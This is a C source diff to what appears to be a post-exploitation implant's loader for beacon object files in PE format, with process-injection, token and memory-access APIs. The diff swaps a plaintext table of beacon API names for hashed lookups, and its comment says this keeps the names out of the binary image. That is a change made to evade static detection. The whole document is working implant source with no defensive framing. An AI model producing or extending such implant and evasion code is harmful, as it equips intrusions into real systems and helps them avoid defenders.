@@ -21,6 +21,7 @@
 #include "gargleint.h"
 #include "syscalls.h"
 #include "sleepmask_bofwin.h"
+#include "bofpe_names.h"
 
 #define RELOC_ENDTABLE 0
 #define RELOC_ADDR64   1
@@ -1313,86 +1314,23 @@ BOOL command_inline_execute_object_parsed(char * objblob, int objlen, DWORD entr
  * ==================================================================== */
 #define BOFPE_MAGIC 0x626F6670   /* "bofp" - must match PostExInlineObject */
 
-typedef struct {
-	const char * name;
-	size_t       off;
-} BOFPE_API_MAP;
-
-/* beacon.dll import name -> BOFF_FUNCTIONS field. Keep in sync with the
- * struct above; unknown names fail with 0x52 so the operator sees them. */
-static const BOFPE_API_MAP bofpe_apis[] = {
-	{ "LoadLibraryA",                   offsetof(BOFF_FUNCTIONS, LoadLibraryA) },
-	{ "FreeLibrary",                    offsetof(BOFF_FUNCTIONS, FreeLibrary) },
-	{ "GetProcAddress",                 offsetof(BOFF_FUNCTIONS, GetProcAddress) },
-	{ "GetModuleHandleA",               offsetof(BOFF_FUNCTIONS, GetModuleHandleA) },
-	{ "BeaconDataParse",                offsetof(BOFF_FUNCTIONS, BeaconDataParse) },
-	{ "BeaconDataPtr",                  offsetof(BOFF_FUNCTIONS, BeaconDataPtr) },
-	{ "BeaconDataInt",                  offsetof(BOFF_FUNCTIONS, BeaconDataInt) },
-	{ "BeaconDataShort",                offsetof(BOFF_FUNCTIONS, BeaconDataShort) },
-	{ "BeaconDataLength",               offsetof(BOFF_FUNCTIONS, BeaconDataLength) },
-	{ "BeaconDataExtract",              offsetof(BOFF_FUNCTIONS, BeaconDataExtract) },
-	{ "BeaconFormatAlloc",              offsetof(BOFF_FUNCTIONS, BeaconFormatAlloc) },
-	{ "BeaconFormatReset",              offsetof(BOFF_FUNCTIONS, BeaconFormatReset) },
-	{ "BeaconFormatAppend",             offsetof(BOFF_FUNCTIONS, BeaconFormatAppend) },
-	{ "BeaconFormatPrintf",             offsetof(BOFF_FUNCTIONS, BeaconFormatPrintf) },
-	{ "BeaconFormatToString",           offsetof(BOFF_FUNCTIONS, BeaconFormatToString) },
-	{ "BeaconFormatFree",               offsetof(BOFF_FUNCTIONS, BeaconFormatFree) },
-	{ "BeaconFormatInt",                offsetof(BOFF_FUNCTIONS, BeaconFormatInt) },
-	{ "BeaconOutput",                   offsetof(BOFF_FUNCTIONS, BeaconOutput) },
-	{ "BeaconPrintf",                   offsetof(BOFF_FUNCTIONS, BeaconPrintf) },
-	{ "BeaconErrorD",                   offsetof(BOFF_FUNCTIONS, BeaconErrorD) },
-	{ "BeaconErrorDD",                  offsetof(BOFF_FUNCTIONS, BeaconErrorDD) },
-	{ "BeaconErrorNA",                  offsetof(BOFF_FUNCTIONS, BeaconErrorNA) },
-	{ "BeaconUseToken",                 offsetof(BOFF_FUNCTIONS, BeaconUseToken) },
-	{ "BeaconRevertToken",              offsetof(BOFF_FUNCTIONS, BeaconRevertToken) },
-	{ "BeaconIsAdmin",                  offsetof(BOFF_FUNCTIONS, BeaconIsAdmin) },
-	{ "BeaconGetSpawnTo",               offsetof(BOFF_FUNCTIONS, BeaconGetSpawnTo) },
-	{ "BeaconInjectProcess",            offsetof(BOFF_FUNCTIONS, BeaconInjectProcess) },
-	{ "BeaconInjectTemporaryProcess",   offsetof(BOFF_FUNCTIONS, BeaconInjectTemporaryProcess) },
-	{ "BeaconSpawnTemporaryProcess",    offsetof(BOFF_FUNCTIONS, BeaconSpawnTemporaryProcess) },
-	{ "BeaconCleanupProcess",           offsetof(BOFF_FUNCTIONS, BeaconCleanupProcess) },
-	{ "toWideChar",                     offsetof(BOFF_FUNCTIONS, toWideChar) },
-	{ "BeaconInformation",              offsetof(BOFF_FUNCTIONS, BeaconInformation) },
-	{ "BeaconAddValue",                 offsetof(BOFF_FUNCTIONS, BeaconAddValue) },
-	{ "BeaconGetValue",                 offsetof(BOFF_FUNCTIONS, BeaconGetValue) },
-	{ "BeaconRemoveValue",              offsetof(BOFF_FUNCTIONS, BeaconRemoveValue) },
-	{ "BeaconDataStoreGetItem",         offsetof(BOFF_FUNCTIONS, BeaconDataStoreGetItem) },
-	{ "BeaconDataStoreProtectItem",     offsetof(BOFF_FUNCTIONS, BeaconDataStoreProtectItem) },
-	{ "BeaconDataStoreUnprotectItem",   offsetof(BOFF_FUNCTIONS, BeaconDataStoreUnprotectItem) },
-	{ "BeaconDataStoreMaxEntries",      offsetof(BOFF_FUNCTIONS, BeaconDataStoreMaxEntries) },
-	{ "BeaconGetCustomUserData",        offsetof(BOFF_FUNCTIONS, BeaconGetCustomUserData) },
-	{ "BeaconDownload",                 offsetof(BOFF_FUNCTIONS, BeaconDownload) },
-	{ "BeaconGetSyscallInformation",    offsetof(BOFF_FUNCTIONS, BeaconGetSyscallInformation) },
-	{ "BeaconReadProcessMemory",        offsetof(BOFF_FUNCTIONS, BeaconReadProcessMemory) },
-	{ "BeaconVirtualAlloc",                offsetof(BOFF_FUNCTIONS, BeaconVirtualAlloc) },
-	{ "BeaconVirtualAllocEx",              offsetof(BOFF_FUNCTIONS, BeaconVirtualAllocEx) },
-	{ "BeaconVirtualProtect",              offsetof(BOFF_FUNCTIONS, BeaconVirtualProtect) },
-	{ "BeaconVirtualProtectEx",            offsetof(BOFF_FUNCTIONS, BeaconVirtualProtectEx) },
-	{ "BeaconVirtualFree",                 offsetof(BOFF_FUNCTIONS, BeaconVirtualFree) },
-	{ "BeaconGetThreadContext",            offsetof(BOFF_FUNCTIONS, BeaconGetThreadContext) },
-	{ "BeaconSetThreadContext",            offsetof(BOFF_FUNCTIONS, BeaconSetThreadContext) },
-	{ "BeaconResumeThread",                offsetof(BOFF_FUNCTIONS, BeaconResumeThread) },
-	{ "BeaconOpenProcess",                 offsetof(BOFF_FUNCTIONS, BeaconOpenProcess) },
-	{ "BeaconOpenThread",                  offsetof(BOFF_FUNCTIONS, BeaconOpenThread) },
-	{ "BeaconCloseHandle",                 offsetof(BOFF_FUNCTIONS, BeaconCloseHandle) },
-	{ "BeaconUnmapViewOfFile",             offsetof(BOFF_FUNCTIONS, BeaconUnmapViewOfFile) },
-	{ "BeaconVirtualQuery",                offsetof(BOFF_FUNCTIONS, BeaconVirtualQuery) },
-	{ "BeaconDuplicateHandle",             offsetof(BOFF_FUNCTIONS, BeaconDuplicateHandle) },
-	{ "BeaconWriteProcessMemory",          offsetof(BOFF_FUNCTIONS, BeaconWriteProcessMemory) },
-	{ "BeaconDisableBeaconGate",           offsetof(BOFF_FUNCTIONS, BeaconDisableBeaconGate) },
-	{ "BeaconEnableBeaconGate",            offsetof(BOFF_FUNCTIONS, BeaconEnableBeaconGate) },
-	{ "BeaconDisableBeaconGateMasking",    offsetof(BOFF_FUNCTIONS, BeaconDisableBeaconGateMasking) },
-	{ "BeaconEnableBeaconGateMasking",     offsetof(BOFF_FUNCTIONS, BeaconEnableBeaconGateMasking) },
-};
-
-static void * bofpe_resolve_api(BOFF_FUNCTIONS * f, const char * name) {
-	size_t i;
-	for (i = 0; i < sizeof(bofpe_apis) / sizeof(bofpe_apis[0]); i++) {
-		if (strcmp(bofpe_apis[i].name, name) == 0)
-			return (void *)((char *)f + bofpe_apis[i].off);
+/* beacon.dll import name -> BOFF_FUNCTIONS slot: the names and the lookup are
+ * in bofpe_names.h, as hashes - the names themselves are not in the image.
+ * This pins their order to the struct: name i of the list is field i of the
+ * table, one pointer each, which is what lets the lookup hand out a slot.
+ * Unknown names fail with 0x52 so the operator sees them. */
+#define BOFPE_OFF(tok) offsetof(BOFF_FUNCTIONS, tok),
+static constexpr size_t bofpe_offs[] = { BOFPE_API_NAMES(BOFPE_OFF) };
+#undef BOFPE_OFF
+static constexpr bool bofpe_offs_in_order() {
+	for (size_t i = 0; i < BOFPE_COUNT; i++) {
+		if (bofpe_offs[i] != i * sizeof(void *))
+			return false;
 	}
-	return NULL;
+	return true;
 }
+static_assert(BOFPE_COUNT == (size_t)62 && bofpe_offs_in_order(),
+	"bofpe_names.h must list the BOFF_FUNCTIONS fields in bapi.txt order");
 
 static BOOL bofpe_rva_ok(char * base, SIZE_T image, DWORD rva, DWORD size) {
 	return rva != 0 && (SIZE_T)rva + size <= image;
@@ -1461,7 +1399,7 @@ static BOOL bofpe_imports(BOFF_FUNCTIONS * f, char * base, SIZE_T image, IMAGE_N
 			return FALSE;
 		dllName = base + desc->Name;
 
-		if (_stricmp(dllName, "beacon.dll") == 0) {
+		if (bofpe_is_beacon_dll(dllName)) {
 			isBeacon = TRUE;
 		}
 		else {
@@ -1500,8 +1438,8 @@ static BOOL bofpe_imports(BOFF_FUNCTIONS * f, char * base, SIZE_T image, IMAGE_N
 						 * a dllimport call dereferences the IAT exactly once,
 						 * so the slot must hold the function pointer itself
 						 * (COFF BOFs load through the field address instead) */
-						void * fieldAddr = bofpe_resolve_api(f, (char *)byName->Name);
-						proc = fieldAddr != NULL ? *(void **)fieldAddr : NULL;
+						void ** field = bofpe_resolve((void **)f, (char *)byName->Name);
+						proc = field != NULL ? *field : NULL;
 					}
 					else {
 						proc = (void *)f->GetProcAddress(mod, (char *)byName->Name);
